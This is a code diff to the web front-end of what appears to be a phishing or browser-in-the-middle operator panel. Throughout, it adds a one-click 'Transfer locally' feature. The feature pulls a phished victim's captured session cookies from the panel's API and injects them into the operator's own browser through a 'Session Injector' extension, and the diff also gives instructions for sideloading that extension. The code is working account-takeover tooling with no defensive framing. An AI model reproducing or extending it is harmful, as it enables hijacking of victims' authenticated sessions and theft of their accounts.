@@ -243,6 +243,9 @@ async function renderBitmLinksView() {
       if (l.provider_host) prov += '<div class="dim mono" style="font-size:11px;margin-top:3px">' + esc(l.provider_host) + '</div>';
       var linkCell = l.takeover_url ? '<span class="copy mono trunc" style="display:inline-block;max-width:320px;vertical-align:middle" data-act="copy" data-copy="' + esc(l.takeover_url) + '" title="' + esc(l.takeover_url) + '">' + esc(l.takeover_url) + '</span>' : '<span class="dim">no link</span>';
       var actions = '';
+      if (l.session_exists && l.cookie_count > 0 && l.session_db_id) {
+        actions += '<button class="btn xs primary" data-act="transfer-local" data-id="' + esc(l.session_db_id) + '" title="Inject this session into your local browser; the live link stays untouched">Transfer locally</button>';
+      }
       if (l.takeover_url) {
         actions += '<button class="btn xs primary" data-act="open-target" data-copy="' + esc(l.takeover_url) + '">Open</button>' +
                    '<button class="btn xs" data-act="copy" data-copy="' + esc(l.takeover_url) + '">Copy</button>';
@@ -325,7 +328,7 @@ async function openSession(id) {
     '<div class="field"><label>Cookies ' + (s.has_tokens ? '<span class="badge ' + (s.usable ? 'ok' : 'mut') + '">' + s.token_count + ' stored</span>' : '<span class="badge mut">none</span>') + '</label><div class="pre">' + esc(tok) + '</div></div>';
   openDrawer('Session #' + s.id + ' · ' + esc(s.phishlet), body,
     (s.custom && s.custom.bitm_takeover_url ? '<button class="btn sm primary" data-act="open-target" data-copy="' + esc(s.custom.bitm_takeover_url) + '">Open BitM</button>' : '') +
-    (s.has_tokens && s.stage >= 2 ? '<button class="btn sm ' + (s.usable ? 'primary' : '') + '" data-act="inject" data-id="' + s.id + '">Take over</button>' : '') +
+    (s.has_tokens && s.stage >= 2 ? '<button class="btn sm ' + (s.usable ? 'primary' : '') + '" data-act="transfer-local" data-id="' + s.id + '">Transfer locally</button>' : '') +
     '<button class="btn sm" data-act="sess-export" data-id="' + s.id + '">Cookies JSON</button>' +
     '<button class="btn sm danger" data-act="sess-del" data-id="' + s.id + '">Delete</button>');
   function row(k, v, copyv) {
@@ -337,9 +340,13 @@ async function openSession(id) {
 document.addEventListener('ext-ready', function () { S.ext = true; pushSessions(); window.postMessage({ type: 'EXT_QUERY' }, '*'); });
 window.addEventListener('ext-state', function (e) {
   var d = e.detail || {};
+  S.ext = true;
   S.extMode = d.mode || '';
   S.extCanProfile = !!d.canProfile;
 });
+// Probe once on load: if the content script ran before this page script, the
+// ext-ready event was missed; content.js answers EXT_QUERY with ext-state.
+try { window.postMessage({ type: 'EXT_QUERY' }, '*'); } catch (e) {}
 // The extension was reloaded/updated: this tab's content script is now dead.
 document.addEventListener('ext-gone', function () {
   if (!S.ext) return;
@@ -348,11 +355,16 @@ document.addEventListener('ext-gone', function () {
 });
 window.addEventListener('inject-result', function (e) {
   var r = e.detail || {}; var el = $('#injResult');
-  if (!el) return;
-  if (r.error) { el.innerHTML = '<div class="badge err">' + esc(r.error) + '</div>'; return; }
-  el.innerHTML = '<div class="badge ok">' + (r.success || 0) + ' cookies into ' + esc(r.where || 'the browser') +
-    (r.failed ? '</div><div class="badge warn mt8">' + r.failed + ' could not be set' : '') + '</div>' +
-    (r.cleared ? '<div class="hint mt8">' + r.cleared + ' stale cookies cleared first</div>' : '');
+  if (el) {
+    if (r.error) { el.innerHTML = '<div class="badge err">' + esc(r.error) + '</div>'; }
+    else {
+      el.innerHTML = '<div class="badge ok">' + (r.success || 0) + ' cookies transferred to ' + esc(r.where || 'your local browser') +
+        (r.failed ? '</div><div class="badge warn mt8">' + r.failed + ' could not be set' : '') + '</div>' +
+        (r.cleared ? '<div class="hint mt8">' + r.cleared + ' stale cookies cleared first</div>' : '');
+    }
+  }
+  if (r.error) toast(r.error, 'err');
+  else if (r.success) toast('Session transferred locally', 'ok');
 });
 // Give the extension the session list: feeds its badge, recent list and auto-open.
 function pushSessions() {
@@ -392,7 +404,38 @@ async function inject(id) {
     downloadCookieFile(d);
     openModal('Session takeover',
       '<p class="muted mb14">Cookies downloaded (<b>' + d.count + '</b>). Install the <b>Session Injector</b> extension for one-click takeover, or import them with Cookie-Editor. The extension can also take a pasted JSON or cookie string.</p>' +
-      '<div class="actions"><button class="btn sm primary" data-act="open-target" data-copy="' + esc(d.target_url) + '">Open target site</button>' +
+      '<div class="actions"><button class="btn sm primary" data-act="ext-download">Download extension</button>' +
+      '<button class="btn sm" data-act="open-target" data-copy="' + esc(d.target_url) + '">Open target site</button>' +
+      '<button class="btn sm" data-act="copy" data-copy="' + esc(d.cookie_header) + '">Copy Cookie header</button>' +
+      '<button class="btn sm" data-act="dl-cookies" data-id="' + id + '">Download JSON</button></div>');
+  }
+}
+// One-click local transfer. Never touches the live link: the operator can
+// delete it from Live links when they no longer need it.
+async function transferLocal(id) {
+  var d = await API.get('/api/v1/sessions/' + id + '/cookies');
+  if (!d.count) { toast('No cookies to transfer', 'err'); return; }
+  S.injectPayload = d;
+  var sess = (S.sessions || []).filter(function (x) { return String(x.id) === String(id); })[0];
+  var who = (sess && sess.username) || d.username || ('session #' + id);
+  if (S.ext) {
+    openModal('Transfer locally',
+      '<p class="muted mb14">Transferring <b>' + esc(who) + '</b> session (<b>' + d.count + '</b> cookies) to your local browser…</p>' +
+      (sess && !sess.usable ? '<div class="note warn mb14">This session is <b>' + esc(sess.stage_name || 'not authenticated') + '</b>. The provider never confirmed the login, so cookies may need a fresh sign-in.</div>' : '') +
+      '<div id="injResult" class="mt14"><span class="dim">Working…</span></div>' +
+      '<div class="hint mt14">Your live link stays active - delete it in <b>Live links</b> whenever you want.</div>' +
+      '<div class="actions mt14">' +
+        '<button class="btn sm" data-act="inject" data-id="' + id + '">Choose window…</button>' +
+        '<button class="btn sm" data-act="dl-cookies" data-id="' + id + '">Download JSON</button>' +
+      '</div>');
+    window.postMessage({ type: 'DO_INJECT', payload: d, mode: '' }, '*');
+  } else {
+    downloadCookieFile(d);
+    openModal('Transfer locally',
+      '<p class="muted mb14">Cookies downloaded (<b>' + d.count + '</b>) for <b>' + esc(who) + '</b>. Install the <b>Session Injector</b> extension for one-click transfer, or import the JSON with Cookie-Editor.</p>' +
+      '<div class="hint mt8">Unzip the extension, open <b>chrome://extensions</b>, turn on <b>Developer mode</b>, then <b>Load unpacked</b>. Your live link stays active - delete it in <b>Live links</b> whenever you want.</div>' +
+      '<div class="actions mt14"><button class="btn sm primary" data-act="ext-download">Download extension</button>' +
+      '<button class="btn sm" data-act="open-target" data-copy="' + esc(d.target_url) + '">Open target site</button>' +
       '<button class="btn sm" data-act="copy" data-copy="' + esc(d.cookie_header) + '">Copy Cookie header</button>' +
       '<button class="btn sm" data-act="dl-cookies" data-id="' + id + '">Download JSON</button></div>');
   }
@@ -470,6 +513,8 @@ var ACTIONS = {
   sess: function (id) { run(function () { return openSession(id); }); },
   'sess-del': function (id) { if (confirm('Delete session #' + id + '?')) run(async function () { await API.del('/api/v1/sessions/' + id); toast('Deleted', 'ok'); closeDrawer(); render(); }); },
   'sess-export': function (id) { window.open(scopeURL('/api/v1/sessions/' + id + '/cookies')); },
+  'transfer-local': function (id) { run(function () { return transferLocal(id); }); },
+  'ext-download': function () { window.open(scopeURL('/api/v1/extension.zip')); },
   inject: function (id) { run(function () { return inject(id); }); },
   inj: function (mode, el) {
     if (el && el.getAttribute('data-mode')) mode = el.getAttribute('data-mode');
